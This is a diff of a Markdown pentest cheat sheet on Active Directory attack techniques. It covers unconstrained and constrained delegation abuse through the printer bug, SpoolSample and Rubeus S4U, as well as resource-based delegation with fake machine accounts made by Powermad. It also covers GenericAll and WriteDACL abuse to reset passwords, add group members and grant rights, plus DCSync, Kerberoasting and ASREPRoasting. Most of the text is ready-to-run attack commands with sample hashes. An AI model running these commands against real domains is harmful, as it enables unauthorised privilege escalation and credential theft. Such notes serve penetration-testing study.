@@ -224,16 +224,28 @@ There are two types of delegation:
 
 When set for a particular service account, unconstrained delegation allows delegation to any service to any resource on the domain as a user.
 
-When unconstrained delegation is enabled, the domain controller places uset's TGT inside TGS. When that is presented to the server with unconstrained delegation, the TGT is extracted from TGS and sotred in LSASS. This way the server can reuse the user's TGT to access any other resource as the user.
+When unconstrained delegation is enabled, the domain controller places user's TGT (forwardable TGT) inside TGS. When that is presented to the server with unconstrained delegation, the TGT is extracted from TGS and sotred in LSASS. This way the server can reuse the user's TGT to access any other resource as the user.
 
 > **Note**: Allows the first hop server to request access to **any service** on **any computer** in the domain.
 
-We need to discover computers which have **unconstrained delegation** enabled.
+
+![Unconstrained](../images/unconstrained.png)
+
+
+We need to discover computers which have **unconstrained delegation** enabled. The information is sotred in `userAccountcontrol` property as `TRUSTED_FOR_DELEGATION` which is represented with a value of `0x80000`.
 
 * PowerView:
 ```powershell
 Get-NetComputer -UnConstrained
+Get-NetUser | ?{$_.useraccountcontrol -like "*TRUSTED_FOR_DELEGATION*"}
 ```
+
+* PowerView (dev):
+```powershell
+Get-DomainComputer -Unconstrained
+Get-DomainUser | ?{$_.useraccountcontrol -like "*TRUSTED_FOR_DELEGATION*"}
+```
+
 * ADModule:
 ```powershell
 Get-ADComputer -Filter {TrustedForDelegation -eq $True}
@@ -296,6 +308,7 @@ With the printer bug we can force the Domain Controller to connect to any server
 
 ```
 .\MS-RPRN.exe \\dc01.corp.local \\udeleg.corp.local
+.\SpoolSample.exe DC01 UDELEG
 ```
 
 On the listener we will receive a Ticket TGT from the DC machine account `DC01$`:
@@ -314,7 +327,7 @@ On the listener we will receive a Ticket TGT from the DC machine account `DC01$`
 
 ```
 
-Finally we can import it with Rubeus, execute a Pass-The-Ticket and do a DCSync Attack to retrieve Administrator NTLM hash.
+Since the DC$ account has no admins rights over the DC, which is a windows security feature, we can import it with Rubeus, execute a Pass-The-Ticket and do a DCSync Attack to retrieve Administrator NTLM hash.
 
 ```powershell
 .\Rubeus.exe ptt /ticket:<b64ticket>
@@ -393,8 +406,8 @@ kekeo # tgt::ask /user:websvC /domain:dollarcorp.moneycorp.local /rc4:cc098f204c
 * **Rubeus**:
 
 ```
-.\Rubeus.exe asktgt /user:websvC /rc4:cc098f204c5887eaa8253e7c2749156f /opsec /nowrap
-.\Rubeus.exe asktgt /user:websvC /aes256:babf31e0d787aac5c9cc0ef38c51bab5a2d2ece608181fb5f1d492ea55f61f05 /opsec /nowrap
+.\Rubeus.exe asktgt /user:websvC /domain:corp /rc4:cc098f204c5887eaa8253e7c2749156f /opsec /nowrap
+.\Rubeus.exe asktgt /user:websvC /domain:corp /aes256:babf31e0d787aac5c9cc0ef38c51bab5a2d2ece608181fb5f1d492ea55f61f05 /opsec /nowrap
 ```
 
 ##### S4U Request
@@ -410,12 +423,15 @@ kekeo # tgs::s4u /tgt:TGT_websvC@DOLLARCORP.MONEYCORP.LOCAL_krbtgt~dollarcorp.mo
 
 * **Rubeus**:
 
+Important to remember that the following command will request 2 tickets. The first one is the S4U ticket and the second one the S4U2proxy. The useful ticket is the second one.
+
 ```powershell
 .\Rubeus.exe s4u /user:DCORP-ADMINSRV$ /rc4:5e77978a734e3a7f3895fb0fdbda3b96 [/aes256:XXXX] /impersonateuser:Administrator /msdsspn:"TIME/dcorp-dc.dollarcorp.moneycorp.local" /altservice:LDAP /ticket:[b64-ticket]
 ```
 
 > **Note**: The delegation occurs not only for the specified service but for any service running under the same account. The is no validation for the SPN specified.
 
+> **Note**: The `altservice` will work if the SPN configured for constrained delegation **only uses the service and hostname** like `TIME/dc.corp.com` and not `MSSql/sqlserver.corp.com:1443`.
 
 ##### Inject TGS
 
@@ -435,7 +451,7 @@ It is also possible to create a process with that Tiket in order to impersonate 
 
 #### Abusing S4U2self extension
 
-Machines do not get remote local admin access to themserlver over CIFS, but we can abuse S4U2self to obtain a TGS to itself, as a user we know is a local admin
+Machines do not get remote local admin access to themselves over CIFS, but we can abuse S4U2self to obtain a TGS to itself, as a user we know is a local admin
 
 If we obtain a TGT for a computer (there are different ways to obtain it without being admin for example using the Printer Bug), we can craft a TGS for CIFS using the alternative service.
 
@@ -473,10 +489,14 @@ RBCD reverses this concept and puts control in the hands of the backend via the 
 
 * PowerView (dev):
 ```powershell
-Get-DomainComputer | Get-DomainObjectAcl -ResolveGUIDs |  ?{$_.ActiveDirectoryRights -match "WriteProperty|GenericWrite|GenericAll|WriteDacl" -and $_.SecurityIdentifier -match "S-1-5-21-569305411-121244042-2357301523-[\d]{4,10}"}
+$sid = Get-DomainSid; Get-DomainComputer | Get-DomainObjectAcl -ResolveGUIDs |  ?{$_.ActiveDirectoryRights -match "WriteProperty|GenericWrite|GenericAll|WriteDacl" -and $_.SecurityIdentifier -match "$sid-[\d]{4,10}"} | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_}
+
+# or check for current user
+
+Get-DomainComputer | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $("$env:UserDomain\$env:Username")) {$_}}
 ```
 
-We need to use a computer account, we can use one we have compromised or we can join a fake one to the domain.
+We need to use a computer account or a user with an SPN, we can use one we have compromised or we can join a fake one to the domain.
 
 To start the attack, we need it SID.
 
@@ -487,7 +507,8 @@ Get-DomainComputer -Identity WKSTN-2 -Properties objectSid
 We will need to create a security descriptor with this SID:
 
 ```powershell
-$rsd = New-Object Security.AccessControl.RawSecurityDescriptor "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;S-1-5-21-569305411-121244042-2357301523-1109)"
+$sid =Get-DomainComputer -Identity myComputer -Properties objectsid | Select -Expand objectsid
+$rsd = New-Object Security.AccessControl.RawSecurityDescriptor "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$sid)"
 $rsdb = New-Object byte[] ($rsd.BinaryLength)
 $rsd.GetBinaryForm($rsdb, 0)
 ```
@@ -495,12 +516,6 @@ And finally modify its property `msDS-AllowdToActOnBehalfOfOtherIdentity`.
 
 ```powershell
 Get-DomainComputer -Identity "dc-2" | Set-DomainObject -Set @{'msDS-AllowedToActOnBehalfOfOtherIdentity' = $rsdb} -Verbose
-```
-
-One-liner command:
-
-```
-$rsd = New-Object Security.AccessControl.RawSecurityDescriptor "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;S-1-5-21-569305411-121244042-2357301523-1109)"; $rsdb = New-Object byte[] ($rsd.BinaryLength); $rsd.GetBinaryForm($rsdb, 0); Get-DomainComputer -Identity "dc-2" | Set-DomainObject -Set @{'msDS-AllowedToActOnBehalfOfOtherIdentity' = $rsdb} -Verbose
 ```
 
 Next, we can use our compromised machine account to perform S4U impersonation with Rubeus. The `s4u` command requires a TGT,RC4 or AES hash. Since we have elevated access to that machine account, we can extract a TGT from memory.
@@ -514,8 +529,8 @@ Then perform the S4U.
 ```powershell
 .\Rubeus.exe s4u /user:WKSTN-2$ /impersonateuser:administrator /msdsspn:cifs/dc-2.corp.local /ticket:<base64ticket> /nowrap
 ```
-Finally pass the ticket into a logon session for use.
 
+Finally pass the ticket into a logon session for use.
 
 > **Note**: To clear up, remove the `msDS-AllowdToActOnBehalfOfOtherIdentity` entry:
 >
@@ -526,9 +541,9 @@ Finally pass the ticket into a logon session for use.
 By default, every domain user can join up to 10 computers to the domain, this is specified on the `ms-DS-MachineAccountQuota` attribute of the domain object.
 
 ```powershell
-Get-DomainObject -Identity "DC=corp,DC=local" -Properties ms-DS-MachineAccountQuota
+Get-DomainObject -Identity corp -Properties ms-DS-MachineAccountQuota
 ```
-We can use `StandIn` to create a computer with a random password.
+We can use `StandIn` or `Powermad.ps1` to create a computer with a random password.
 
 * [https://github.com/FuzzySecurity/StandIn](https://github.com/FuzzySecurity/StandIn)
 
@@ -542,6 +557,14 @@ We can use `StandIn` to create a computer with a random password.
 
 [+] Machine account added to AD..
 ```
+* [https://github.com/Kevin-Robertson/Powermad](https://github.com/Kevin-Robertson/Powermad)
+
+```powershell
+PS C:\Tools> . .\Powermad.ps1
+PS C:\Tools> New-MachineAccount -MachineAccount myComputer -Password $(ConvertTo-SecureString 'benjugat' -AsPlainText -Force)
+[+] Machine account myComputer added
+```
+
 With Rubeus we can calculate their hashes.
 
 ```powershell
@@ -797,22 +820,56 @@ Search ACLs on the entire Domain.
 ```powershell
 Get-DomainObjectAcl -SearchBase "CN=Users,DC=dev,DC=cyberbotic,DC=io" | ? { $_.ActiveDirectoryRights -match "GenericAll|WriteProperty|WriteDacl" -and $_.SecurityIdentifier -match "S-1-5-21-3263068140-2042698922-2891547269-[\d]{4,10}" } | select ObjectDN, ActiveDirectoryRights, SecurityIdentifier | fl
 ```
-### Reset User Password
+### Abusing GenericAll
 
-If we have `GenericAll` we can change the password of a user.
+`GenericAll` access right gives us full control of the targeted object.
 
-```powershell
-net user bob Password! /domain
-```
+#### Over a User
 
-### Modify Domain Group Membership
-
-We can add users to a group.
+Let's enumerate all domain users that our current account has a `GenericAll` rights to.
 
 ```powershell
-net group "Domain Admins" bob /add /domain
+Get-DomainUser | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $("$env:UserDomain\$env:Username")) {$_}}
 ```
-### Set SPN (Kerberoasting)
+
+> **Note**: With the previous command we are checking if our user has the ACL. Remember to do the same with the groups we are member of.
+
+With `GenericAll` over a user we can change his password.
+
+```
+net user targetuser P4ssw0rd /domain
+```
+
+#### Over a Group
+
+Let's enumerate all groups that our current accoutn has a `GenericAll`.
+
+```powershell
+Get-DomainGroup | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $("$env:UserDomain\$env:Username")) {$_}}
+```
+
+> **Note**: With the previous command we are checking if our user has the ACL. Remember to do the same with the groups we are member of.
+
+We can add a user to the domain group.
+
+```
+net group TargetGroup benjugat /domain /add
+```
+
+### Abusing WriteDACL
+
+`WriteDACL` grants permission to modify the DACL itself.
+
+```
+Get-DomainUser | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $("$env:UserDomain\$env:Username")) {$_}}
+```
+
+We can use `Add-DomainObjectAcl` to apply additional access rights such as `GenericAll`, `GenericWrite` or `DCSync` if it's the domain object.
+
+```powershell
+Add-DomainObjectAcl -TargetIdentity <targetusername> -PrincipalIdentity <our_user> -Rights All
+```
+#### Set SPN (Kerberoasting)
 
 With enough privileges such as `GenericAll` or `GenericWrite`, a target user's SPN can be set to anything which is unique in the domain. We can then request a TGS without special privileges and the TGS can be kerberoasted.
 
@@ -857,7 +914,7 @@ Inovoke-Mimikatz -Command '"kerberos::list /export"'
 ```
 And finally same as *Kerberoasting*, you can crack the ticket with `tgsrepcrack.py`.
 
-### Disable PreAuth of a User (ASREPRoasting)
+#### Disable PreAuth of a User (ASREPRoasting)
 
 A user with `GenericAll` or `GenericWrite`, kerberos preauth can be disabled.
 
